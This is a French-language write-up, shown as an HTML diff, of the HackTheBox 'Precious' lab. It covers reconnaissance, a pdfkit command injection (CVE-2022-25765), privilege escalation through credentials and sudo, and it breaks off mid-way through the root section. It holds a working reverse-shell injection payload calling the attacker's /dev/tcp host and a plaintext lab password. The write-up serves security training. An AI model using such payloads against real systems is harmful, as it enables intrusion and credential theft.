@@ -1,0 +1,373 @@
+<!DOCTYPE html>
+<html lang="fr-FR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, minimum-scale=1.0" />
+<meta name="author" content="6r3g">
+<meta name="description" content="**Precious** : une petite box classée easy avec pour le flag user une vulnerabilité de type injection de commande sur une version récente de *pdfkit* (somme toutes assez facile d&#39;accès) et pour le root via une élévation de privilège via un chemin non contraint.">
+<meta name="keywords" content="htb, precious, pdfkit, ruby">
+<title>HTB - Precious | BLOG.6R3G.FR</title>
+<link rel="preload" href="/fonts/ibm-plex-mono-latin-400-normal.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="/css/main.min.90a2fbb3a1e868c2a3b4f7c3209b7f66575418c52679083333b12a1d0c164bc9.css" integrity="sha256-kKL7s6HoaMKjtPfDIJt/ZldUGMUmeQgzM7EqHQwWS8k=">
+
+<style type="text/css" media="screen">
+  @media (prefers-color-scheme: dark) { 
+    /* Sober, high-contrast syntax colours for RFCish.
+   Text stays black (or light grey in dark mode); keywords are bold,
+   comments italic. A few muted colours separate strings, numbers and names.
+   Every colour keeps a contrast ratio of at least 4.5:1 on the page background. */
+/* PreWrapper */ .chroma { color: var(--fg); background-color: transparent; }
+/* Error: the lexer is often wrong on config files, do not highlight */ .chroma .err { color: inherit; background: none; }
+/* LineHighlight */ .chroma .hl { background-color: #333333; }
+/* LineNumbers */ .chroma .lnt, .chroma .ln { white-space: pre; user-select: none; margin-right: 0.4em; padding: 0 0.4em; color: #a8a8a8; }
+/* LineTable */ .chroma .lntable, .chroma .lntd { border-spacing: 0; padding: 0; margin: 0; border: 0; vertical-align: top; }
+/* Line links */ .chroma .lnlinks { outline: none; text-decoration: none; color: inherit; }
+/* Keywords */ .chroma .k, .chroma .kc, .chroma .kd, .chroma .kn, .chroma .kp, .chroma .kr, .chroma .kt { color: #ffffff; font-weight: 700; }
+/* Comments */ .chroma .c, .chroma .ch, .chroma .cm, .chroma .c1, .chroma .cs, .chroma .cp, .chroma .cpf { color: #a8a8a8; font-style: italic; }
+/* Strings */ .chroma .s, .chroma .sa, .chroma .sb, .chroma .sc, .chroma .dl, .chroma .sd, .chroma .s2, .chroma .se, .chroma .sh, .chroma .si, .chroma .sx, .chroma .sr, .chroma .s1, .chroma .ss { color: #8fd19e; }
+/* Numbers and literals */ .chroma .m, .chroma .mb, .chroma .mf, .chroma .mh, .chroma .mi, .chroma .il, .chroma .mo, .chroma .l, .chroma .ld { color: #f2b46d; }
+/* Functions, classes, builtins, tags */ .chroma .nf, .chroma .fm, .chroma .nc, .chroma .nb, .chroma .bp, .chroma .nt, .chroma .nd, .chroma .ne, .chroma .nn { color: #c9aefc; }
+/* Attributes, properties, variables */ .chroma .na, .chroma .py, .chroma .nv, .chroma .vc, .chroma .vg, .chroma .vi, .chroma .no { color: #e8c886; }
+/* Diff */ .chroma .gd { color: #ff8f86; } .chroma .gi { color: #8fd19e; }
+/* Generic */ .chroma .ge { font-style: italic; } .chroma .gs { font-weight: 700; } .chroma .gh, .chroma .gu { font-weight: 700; } .chroma .gp { color: #a8a8a8; user-select: none; }
+
+  }
+  @media (prefers-color-scheme: light) { 
+    /* Sober, high-contrast syntax colours for RFCish.
+   Text stays black (or light grey in dark mode); keywords are bold,
+   comments italic. A few muted colours separate strings, numbers and names.
+   Every colour keeps a contrast ratio of at least 4.5:1 on the page background. */
+/* PreWrapper */ .chroma { color: var(--fg); background-color: transparent; }
+/* Error: the lexer is often wrong on config files, do not highlight */ .chroma .err { color: inherit; background: none; }
+/* LineHighlight */ .chroma .hl { background-color: #e3e3e3; }
+/* LineNumbers */ .chroma .lnt, .chroma .ln { white-space: pre; user-select: none; margin-right: 0.4em; padding: 0 0.4em; color: #595959; }
+/* LineTable */ .chroma .lntable, .chroma .lntd { border-spacing: 0; padding: 0; margin: 0; border: 0; vertical-align: top; }
+/* Line links */ .chroma .lnlinks { outline: none; text-decoration: none; color: inherit; }
+/* Keywords */ .chroma .k, .chroma .kc, .chroma .kd, .chroma .kn, .chroma .kp, .chroma .kr, .chroma .kt { color: #000000; font-weight: 700; }
+/* Comments */ .chroma .c, .chroma .ch, .chroma .cm, .chroma .c1, .chroma .cs, .chroma .cp, .chroma .cpf { color: #595959; font-style: italic; }
+/* Strings */ .chroma .s, .chroma .sa, .chroma .sb, .chroma .sc, .chroma .dl, .chroma .sd, .chroma .s2, .chroma .se, .chroma .sh, .chroma .si, .chroma .sx, .chroma .sr, .chroma .s1, .chroma .ss { color: #0b5a1e; }
+/* Numbers and literals */ .chroma .m, .chroma .mb, .chroma .mf, .chroma .mh, .chroma .mi, .chroma .il, .chroma .mo, .chroma .l, .chroma .ld { color: #8a3a00; }
+/* Functions, classes, builtins, tags */ .chroma .nf, .chroma .fm, .chroma .nc, .chroma .nb, .chroma .bp, .chroma .nt, .chroma .nd, .chroma .ne, .chroma .nn { color: #5b2a86; }
+/* Attributes, properties, variables */ .chroma .na, .chroma .py, .chroma .nv, .chroma .vc, .chroma .vg, .chroma .vi, .chroma .no { color: #6b4a00; }
+/* Diff */ .chroma .gd { color: #a30000; } .chroma .gi { color: #0b5a1e; }
+/* Generic */ .chroma .ge { font-style: italic; } .chroma .gs { font-weight: 700; } .chroma .gh, .chroma .gu { font-weight: 700; } .chroma .gp { color: #595959; user-select: none; }
+ 
+  }
+</style>
+<style>
+   
+  :root { --label-figure: "Figure"; --label-colon: " :"; }
+</style>
+<link rel="icon" href="/img/favicon.ico" type="image/x-icon" />
+</head>
+<body>
+<header>
+<div>
+	<a class="title" href="/">BLOG.6R3G.FR</a>
+  </div>
+  <div>
+  
+  
+  <nav>
+  <input type="checkbox" id="menu-toggle" class="menu-toggle">
+  <label for="menu-toggle" class="hamburger" aria-label="Menu">☰</label>
+  <ul class="nav-links"><li><a class="menu" href="/">BLOG</a></li><li><a class="menu" href="https://notes.6r3g.fr/">NOTES</a></li></ul>
+</nav>
+
+</div>
+</header>
+<main><article>
+    <section class="rfc-front">
+	<div class="rfc-header">
+		<div>
+			<div>Statut : PUBLIÉ</div>
+			<div>Aussi en : Null</div>
+			<div>Catégorie : <a href="/categories/write-up/">Write-Up</a></div>
+		</div>
+		<div class="right">
+			<div>6r3g</div>
+			<div>mai 2023</div>
+			<div>Série : <a href="/series/hackthebox/">HackTheBox</a></div>
+		</div>
+	</div>
+
+	<h1 class="rfc-title">HTB - Precious</h1>
+<ul class="tags post-tags">
+  <li><a href="/tags/htb/">#htb</a></li>
+  <li><a href="/tags/precious/">#precious</a></li>
+  <li><a href="/tags/pdfkit/">#pdfkit</a></li>
+  <li><a href="/tags/ruby/">#ruby</a></li>
+</ul>
+	<h2 class="nocount" id="abstract">Résumé</h2>
+	<p><strong>Precious</strong> : une petite box classée easy avec pour le flag user une vulnerabilité de type injection de commande sur une version récente de <em>pdfkit</em> (somme toutes assez facile d&rsquo;accès) et pour le root via une élévation de privilège via un chemin non contraint.</p>
+	<h2 class="nocount" id="status">Statut de ce document</h2>
+	<p>Ce document est une note personnelle publiée à titre informatif. Il ne constitue pas une norme.
+	</p>
+	<h2 class="nocount" id="copyright">Droits d’auteur</h2>
+	<p>6r3g © 2026</p>
+	<h2 class="nocount" id="toc">Table des matières</h2>
+<nav class="toc" aria-label="Table des matières">
+<a class="l2" href="#reconnaissance"><span class="t">1.  Reconnaissance</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#scans"><span class="t">1.1.  Scans</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#web"><span class="t">1.2.  Web</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l2" href="#exploitation"><span class="t">2.  Exploitation</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#la-vuln%c3%a9rabilit%c3%a9"><span class="t">2.1.  La vulnérabilité</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#shell-en-tant-que-ruby"><span class="t">2.2.  Shell en tant que <code>ruby</code></span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#flag-user"><span class="t">2.3.  Flag user</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#flag-root"><span class="t">2.4.  Flag root</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+</nav>
+</section>
+
+<section class="content">
+	<h2 id="reconnaissance">Reconnaissance<a class="pil" href="#reconnaissance" aria-label="Lien vers cette section">§</a></h2><h3 id="scans">Scans<a class="pil" href="#scans" aria-label="Lien vers cette section">§</a></h3><p>Comme d&rsquo;habitude, un scan généraliste suivi d&rsquo;un scan plus spécifique nous en apprend plus.</p>
+<figure class="code">
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">nmap</span> <span class="l">-p-</span> <span class="l">--min-rate</span> 10000 10.10.11.189
+</span></span><span class="line"><span class="cl"><span class="nf">Starting</span> Nmap 7.80 <span class="o">(</span> <span class="nf">https://nmap.org</span> <span class="o">)</span> at 2023-01-24 13:39 CET
+</span></span><span class="line"><span class="cl"><span class="nf">Nmap</span> scan report for 10.10.11.189
+</span></span><span class="line"><span class="cl"><span class="nf">Host</span> is up <span class="o">(</span><span class="nf">0.099s</span> latency<span class="o">)</span>.
+</span></span><span class="line"><span class="cl"><span class="nf">Not</span> shown: 65533 closed ports
+</span></span><span class="line"><span class="cl"><span class="nf">PORT</span>   STATE SERVICE
+</span></span><span class="line"><span class="cl"><span class="nf">22/tcp</span> open  ssh
+</span></span><span class="line"><span class="cl"><span class="nf">80/tcp</span> open  http
+</span></span></code></pre></div>
+<figcaption>Scan bourrin mais rapide</figcaption>
+</figure><figure class="code">
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">nmap</span> <span class="l">-sCV</span> <span class="l">-p</span> 22,80 10.10.11.189
+</span></span><span class="line"><span class="cl"><span class="nf">Starting</span> Nmap 7.80 <span class="o">(</span> <span class="nf">https://nmap.org</span> <span class="o">)</span> at 2023-01-24 13:40 CET
+</span></span><span class="line"><span class="cl"><span class="nf">Nmap</span> scan report for 10.10.11.189
+</span></span><span class="line"><span class="cl"><span class="nf">Host</span> is up <span class="o">(</span><span class="nf">0.030s</span> latency<span class="o">)</span>.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">PORT</span>   STATE SERVICE VERSION
+</span></span><span class="line"><span class="cl"><span class="nf">22/tcp</span> open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1 <span class="o">(</span><span class="nf">protocol</span> 2.0<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">80/tcp</span> open  http    nginx 1.18.0
+</span></span><span class="line"><span class="cl"><span class="o">|</span><span class="nf">_http-server-header:</span> nginx/1.18.0
+</span></span><span class="line"><span class="cl"><span class="o">|</span><span class="nf">_http-title:</span> Did not follow redirect to http://precious.htb/
+</span></span><span class="line"><span class="cl"><span class="nf">Service</span> Info: OS: Linux<span class="o">;</span> <span class="nf">CPE:</span> cpe:/o:linux:linux_kernel
+</span></span></code></pre></div>
+<figcaption>Scan affiné</figcaption>
+</figure><p>Donc comme prévu, une box linux avec du ssh et du web, ajout dans mon <code>/etc/hosts</code> de l&rsquo;ip avec le nom : <code>10.10.11.189 precious.htb</code></p>
+<h3 id="web">Web<a class="pil" href="#web" aria-label="Lien vers cette section">§</a></h3><p>On découvre une simple page web qui permettrait de convertir une page web ciblée, en un fichier pdf :</p>
+<figure class="photo" id="fig-0">
+<a class="zoom-in" href="#zoom-0" aria-label="Agrandir l’image"><img src="/img/HTB-Precious-0_hu_cdf5e76023b86c39.webp" alt="" width="957" height="476" loading="lazy" decoding="async"></a>
+<figcaption>page web de conversion en pdf</figcaption>
+</figure>
+<div class="zoom photo" id="zoom-0" role="dialog" aria-label="page web de conversion en pdf">
+<a class="zoom-close" href="#fig-0"><span>[fermer]</span></a>
+<img src="/img/HTB-Precious-0.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Precious-0.png">Ouvrir le fichier original</a>
+</div><p>Je teste quelques url extérieures sans succès, pas mieux sur le localhost ou sur <code>http://precious.htb</code></p>
+<p>Le code source de la page ne donne rien de plus, si ce n&rsquo;est la méthode utilisée (<em>POST</em>) et le paramètre (<em>url</em>) à utiliser.</p>
+<figure class="photo" id="fig-1">
+<a class="zoom-in" href="#zoom-1" aria-label="Agrandir l’image"><img src="/img/HTB-Precious-1_hu_454d8fdcb6c22077.webp" alt="" width="969" height="474" loading="lazy" decoding="async"></a>
+<figcaption>Source de la page html</figcaption>
+</figure>
+<div class="zoom photo" id="zoom-1" role="dialog" aria-label="Source de la page html">
+<a class="zoom-close" href="#fig-1"><span>[fermer]</span></a>
+<img src="/img/HTB-Precious-1.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Precious-1.png">Ouvrir le fichier original</a>
+</div><p>Je lance un serveur web avec une page de test pour vérifier le fonctionnement.</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">cd</span> /tmp
+</span></span><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">nano</span> test.html
+</span></span><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">cat</span> test.html
+</span></span><span class="line"><span class="cl">   <span class="o">&lt;</span>!DOCTYPE <span class="nf">html</span><span class="o">&gt;</span>
+</span></span><span class="line"><span class="cl">    <span class="nv">&lt;html&gt;</span>
+</span></span><span class="line"><span class="cl">        <span class="nv">&lt;head&gt;</span>
+</span></span><span class="line"><span class="cl">            <span class="nf">Test</span>
+</span></span><span class="line"><span class="cl">        <span class="o">&lt;</span>/head<span class="o">&gt;</span>
+</span></span><span class="line"><span class="cl">        <span class="nv">&lt;body&gt;</span>
+</span></span><span class="line"><span class="cl">            <span class="nf">Test</span> !
+</span></span><span class="line"><span class="cl">        <span class="o">&lt;</span>/body<span class="o">&gt;</span>
+</span></span><span class="line"><span class="cl">    <span class="o">&lt;</span>/html<span class="o">&gt;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">python3</span> <span class="l">-m</span> http.server 8081 <span class="o">&amp;</span>
+</span></span></code></pre></div><p>Test depuis l&rsquo;appli web</p>
+<figure class="photo" id="fig-2">
+<a class="zoom-in" href="#zoom-2" aria-label="Agrandir l’image"><img src="/img/HTB-Precious-2_hu_bddc13af6a0e0c13.webp" alt="" width="963" height="472" loading="lazy" decoding="async"></a>
+<figcaption>Test depuis l&#39;application web</figcaption>
+</figure>
+<div class="zoom photo" id="zoom-2" role="dialog" aria-label="Test depuis l&#39;application web">
+<a class="zoom-close" href="#fig-2"><span>[fermer]</span></a>
+<img src="/img/HTB-Precious-2.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Precious-2.png">Ouvrir le fichier original</a>
+</div><figure class="code">
+<pre tabindex="0"><code class="language-logs" data-lang="logs">10.10.11.189 - - [24/Jan/2023 13:58:46] &#34;GET /test.html HTTP/1.1&#34; 200 -</code></pre>
+<figcaption>Log de la requête</figcaption>
+</figure><figure class="photo" id="fig-3">
+<a class="zoom-in" href="#zoom-3" aria-label="Agrandir l’image"><img src="/img/HTB-Precious-3_hu_efca8612d4556c53.webp" alt="" width="960" height="477" loading="lazy" decoding="async"></a>
+<figcaption>Retour du test</figcaption>
+</figure>
+<div class="zoom photo" id="zoom-3" role="dialog" aria-label="Retour du test">
+<a class="zoom-close" href="#fig-3"><span>[fermer]</span></a>
+<img src="/img/HTB-Precious-3.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Precious-3.png">Ouvrir le fichier original</a>
+</div><p>Je regarde de plus près un des fichiers pdf généré pour voir&hellip;</p>
+<figure class="code">
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">exiftool</span> bkxpfsdiaihwot0z7ymd1iuf208a8ogg.pdf
+</span></span><span class="line"><span class="cl"><span class="nf">ExifTool</span> Version Number         : 12.16
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Name                       : bkxpfsdiaihwot0z7ymd1iuf208a8ogg.pdf
+</span></span><span class="line"><span class="cl"><span class="nf">Directory</span>                       : .
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Size                       : 9.8 KiB
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Modification Date/Time     : 2023:01:24 11:43:25+01:00
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Access Date/Time           : 2023:01:24 11:43:25+01:00
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Inode Change Date/Time     : 2023:01:24 11:43:25+01:00
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Permissions                : rw-rw----
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Type                       : PDF
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Type Extension             : pdf
+</span></span><span class="line"><span class="cl"><span class="nf">MIME</span> Type                       : application/pdf
+</span></span><span class="line"><span class="cl"><span class="nf">PDF</span> Version                     : 1.4
+</span></span><span class="line"><span class="cl"><span class="nf">Linearized</span>                      : No
+</span></span><span class="line"><span class="cl"><span class="nf">Page</span> Count                      : 1
+</span></span><span class="line"><span class="cl"><span class="nf">Creator</span>                         : Generated by pdfkit v0.8.6
+</span></span></code></pre></div>
+<figcaption>Informations techniques sur le fichier</figcaption>
+</figure><p>La seule information intérresssante est que le fichier est généré par pdfkit en version 0.8.6 , il semble que ce soit une ancienne version.</p>
+<h2 id="exploitation">Exploitation<a class="pil" href="#exploitation" aria-label="Lien vers cette section">§</a></h2><h3 id="la-vulnérabilité">La vulnérabilité<a class="pil" href="#la-vuln%c3%a9rabilit%c3%a9" aria-label="Lien vers cette section">§</a></h3><p>Après quelques recherches on arrive rapidement à la <strong>CVE-2022-25765</strong> et à un <a href="https://security.snyk.io/vuln/SNYK-RUBY-PDFKIT-2869795" target="_blank" rel="noopener">PoC</a> sur son exploitation.</p>
+<figure class="photo" id="fig-4">
+<a class="zoom-in" href="#zoom-4" aria-label="Agrandir l’image"><img src="/img/HTB-Precious-4_hu_516246480d6ab8ec.webp" alt="" width="958" height="473" loading="lazy" decoding="async"></a>
+<figcaption>Je teste le PoC</figcaption>
+</figure>
+<div class="zoom photo" id="zoom-4" role="dialog" aria-label="Je teste le PoC">
+<a class="zoom-close" href="#fig-4"><span>[fermer]</span></a>
+<img src="/img/HTB-Precious-4.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Precious-4.png">Ouvrir le fichier original</a>
+</div><p>ça marche</p>
+<pre tabindex="0"><code class="language-logs" data-lang="logs">10.10.11.189 - - [24/Jan/2023 14:07:38] &#34;GET /test.html%7B&#39;%20ruby&#39;%7D HTTP/1.1&#34; 404 -</code></pre><h3 id="shell-en-tant-que-ruby">Shell en tant que <code>ruby</code><a class="pil" href="#shell-en-tant-que-ruby" aria-label="Lien vers cette section">§</a></h3><p>Après quelques vérifications sur l&rsquo;environnement, quelques exécutions de commandes (pwd, ls , etc&hellip;) ce n&rsquo;est pas très pratique donc je prend un shell avec netcat via cette url en paramètre dans l&rsquo;application web :</p>
+<pre tabindex="0"><code>http://10.10.16.36:8081/test.html{&#39;%20`bash -c &#39;exec bash -i &amp;\&gt;/dev/tcp/10.10.16.36/9001 \&lt;&amp;1&#39;`&#39;}</code></pre><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">nc</span> <span class="l">-lnvp</span> 9001
+</span></span><span class="line"><span class="cl"><span class="nf">Ncat:</span> Version 7.80 <span class="o">(</span> <span class="nf">https://nmap.org/ncat</span> <span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Ncat:</span> Listening on :::9001
+</span></span><span class="line"><span class="cl"><span class="nf">Ncat:</span> Listening on 0.0.0.0:9001
+</span></span><span class="line"><span class="cl"><span class="nf">Ncat:</span> Connection from 10.10.11.189.
+</span></span><span class="line"><span class="cl"><span class="nf">Ncat:</span> Connection from 10.10.11.189:57702.
+</span></span><span class="line"><span class="cl"><span class="nf">bash:</span> cannot set terminal process group <span class="o">(</span><span class="nf">681</span><span class="o">)</span>: Inappropriate ioctl for device
+</span></span><span class="line"><span class="cl"><span class="nf">bash:</span> no job control in this shell
+</span></span><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">whoami</span>
+</span></span><span class="line"><span class="cl"><span class="nf">whoami</span>
+</span></span><span class="line"><span class="cl"><span class="nf">ruby</span>
+</span></span><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">id</span>
+</span></span><span class="line"><span class="cl"><span class="nf">id</span>
+</span></span><span class="line"><span class="cl"><span class="nv">uid</span>=1001<span class="o">(</span><span class="nf">ruby</span><span class="o">)</span> gid=1001<span class="o">(</span><span class="nf">ruby</span><span class="o">)</span> groups=1001<span class="o">(</span><span class="nf">ruby</span><span class="o">)</span>
+</span></span></code></pre></div><p>Upgrade du shell</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">script</span> /dev/null <span class="l">-c</span> bash
+</span></span><span class="line"><span class="cl"><span class="nf">script</span> /dev/null <span class="l">-c</span> bash
+</span></span><span class="line"><span class="cl"><span class="nf">Script</span> started, output log file is <span class="s1">&#39;/dev/null&#39;</span>.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">^Z</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[1]</span>  + 2179 suspended  nc <span class="l">-lnvp</span> 9001
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">stty</span> raw <span class="l">-echo</span><span class="o">;</span> <span class="nf">fg</span> %1
+</span></span><span class="line"><span class="cl"><span class="nf">[1]</span>  + 2179 continued  nc <span class="l">-lnvp</span> 9001
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">id</span>
+</span></span><span class="line"><span class="cl"><span class="nv">uid</span>=1001<span class="o">(</span><span class="nf">ruby</span><span class="o">)</span> gid=1001<span class="o">(</span><span class="nf">ruby</span><span class="o">)</span> groups=1001<span class="o">(</span><span class="nf">ruby</span><span class="o">)</span>
+</span></span></code></pre></div><h3 id="flag-user">Flag user<a class="pil" href="#flag-user" aria-label="Lien vers cette section">§</a></h3><p>En parcourant les différents dossiers, j&rsquo;arrive dans le /home de Ruby, je cherche et trouve le fichier .bundle/config qui contient un mot de passe pour Henry.</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="nf">[ruby@precious:/var/www/pdfapp]</span>$ ls <span class="l">-alF</span> /home/ruby/
+</span></span><span class="line"><span class="cl"><span class="nf">total</span> 28
+</span></span><span class="line"><span class="cl"><span class="nf">drwxr-xr-x</span> 4 ruby ruby 4096 Jan 24 08:24 ./
+</span></span><span class="line"><span class="cl"><span class="nf">drwxr-xr-x</span> 4 root root 4096 Oct 26 08:28 ../
+</span></span><span class="line"><span class="cl"><span class="nf">lrwxrwxrwx</span> 1 root root    9 Oct 26 07:53 .bash_history -<span class="o">&gt;</span> /dev/null
+</span></span><span class="line"><span class="cl"><span class="l">-rw-r--r--</span> <span class="nf">1</span> ruby ruby  220 Mar 27  2022 .bash_logout
+</span></span><span class="line"><span class="cl"><span class="l">-rw-r--r--</span> <span class="nf">1</span> ruby ruby 3526 Mar 27  2022 .bashrc
+</span></span><span class="line"><span class="cl"><span class="nf">dr-xr-xr-x</span> 2 root ruby 4096 Oct 26 08:28 .bundle/
+</span></span><span class="line"><span class="cl"><span class="nf">drwxr-xr-x</span> 3 ruby ruby 4096 Jan 24 08:24 .cache/
+</span></span><span class="line"><span class="cl"><span class="l">-rw-r--r--</span> <span class="nf">1</span> ruby ruby  807 Mar 27  2022 .profile
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">[ruby@precious:/var/www/pdfapp]</span>$ cd /home/ruby/
+</span></span><span class="line"><span class="cl"><span class="nf">[ruby@precious:~]</span>$ ls <span class="l">-alF</span>
+</span></span><span class="line"><span class="cl"><span class="nf">total</span> 28
+</span></span><span class="line"><span class="cl"><span class="nf">drwxr-xr-x</span> 4 ruby ruby 4096 Jan 24 08:24 ./
+</span></span><span class="line"><span class="cl"><span class="nf">drwxr-xr-x</span> 4 root root 4096 Oct 26 08:28 ../
+</span></span><span class="line"><span class="cl"><span class="nf">lrwxrwxrwx</span> 1 root root    9 Oct 26 07:53 .bash_history -<span class="o">&gt;</span> /dev/null
+</span></span><span class="line"><span class="cl"><span class="l">-rw-r--r--</span> <span class="nf">1</span> ruby ruby  220 Mar 27  2022 .bash_logout
+</span></span><span class="line"><span class="cl"><span class="l">-rw-r--r--</span> <span class="nf">1</span> ruby ruby 3526 Mar 27  2022 .bashrc
+</span></span><span class="line"><span class="cl"><span class="nf">dr-xr-xr-x</span> 2 root ruby 4096 Oct 26 08:28 .bundle/
+</span></span><span class="line"><span class="cl"><span class="nf">drwxr-xr-x</span> 3 ruby ruby 4096 Jan 24 08:24 .cache/
+</span></span><span class="line"><span class="cl"><span class="l">-rw-r--r--</span> <span class="nf">1</span> ruby ruby  807 Mar 27  2022 .profile
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">[ruby@precious:~]</span>$ ls <span class="l">-alF</span> .bundle/
+</span></span><span class="line"><span class="cl"><span class="nf">total</span> 12
+</span></span><span class="line"><span class="cl"><span class="nf">dr-xr-xr-x</span> 2 root ruby 4096 Oct 26 08:28 ./
+</span></span><span class="line"><span class="cl"><span class="nf">drwxr-xr-x</span> 4 ruby ruby 4096 Jan 24 08:24 ../
+</span></span><span class="line"><span class="cl"><span class="l">-r-xr-xr-x</span> <span class="nf">1</span> root ruby   62 Sep 26 05:04 config*
+</span></span><span class="line"><span class="cl"><span class="nf">[ruby@precious:~]</span>$ ls <span class="l">-alF</span> .bundle/config
+</span></span><span class="line"><span class="cl"><span class="l">-r-xr-xr-x</span> <span class="nf">1</span> root ruby 62 Sep 26 05:04 .bundle/config*
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">[ruby@precious:~]</span>$ cat .bundle/config
+</span></span><span class="line"><span class="cl"><span class="l">---</span>
+</span></span><span class="line"><span class="cl"><span class="nf">BUNDLE_HTTPS://RUBYGEMS__ORG/:</span> <span class="s2">&#34;henry:Q3c1AqGHtoI0aXAYFH&#34;</span>
+</span></span></code></pre></div><p>SSH en tant que Henry</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">ssh</span> henry@precious.htb
+</span></span><span class="line"><span class="cl"><span class="nf">henry@precious.htb</span><span class="s1">&#39;s password:</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="s1">[henry@precious:~]$ cat user.txt</span>
+</span></span><span class="line"><span class="cl"><span class="s1">c7ea719************************</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="s1">[henry@precious:~]$ id</span>
+</span></span><span class="line"><span class="cl"><span class="s1">uid=1000(henry) gid=1000(henry) groups=1000(henry)</span>
+</span></span></code></pre></div><h3 id="flag-root">Flag root<a class="pil" href="#flag-root" aria-label="Lien vers cette section">§</a></h3><p>Reconnaissance dans l&rsquo;environnement d&rsquo;Henry</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="nf">[henry@precious:~]</span>$ sudo <span class="l">-l</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Matching</span> Defaults entries for henry on precious:
+</span></span><span class="line"><span class="cl">    <span class="nf">env_reset,</span> mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="nf">User</span> henry may run the following commands on precious:
+</span></span><span class="line"><span class="cl">    <span class="o">(</span><span class="nf">root</span><span class="o">)</span> NOPASSWD: /usr/bin/ruby /opt/update_dependencies.rb
+</span></span></code></pre></div><p>Allons voir ce que fait ce <code>/opt/update_dependencies.rb</code> qui peut donc être lancé en tant que root sans password.</p>
+<figure class="code">
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-ruby" data-lang="ruby"><span class="line"><span class="cl"><span class="c1"># Compare installed dependencies with those specified in &#34;dependencies.yml&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="nb">require</span> <span class="s2">&#34;yaml&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="nb">require</span> <span class="s1">&#39;rubygems&#39;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1"># TODO: update versions automatically</span>
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">update_gems</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl"><span class="k">end</span>
+</span></span><span class="line"><span class="cl">
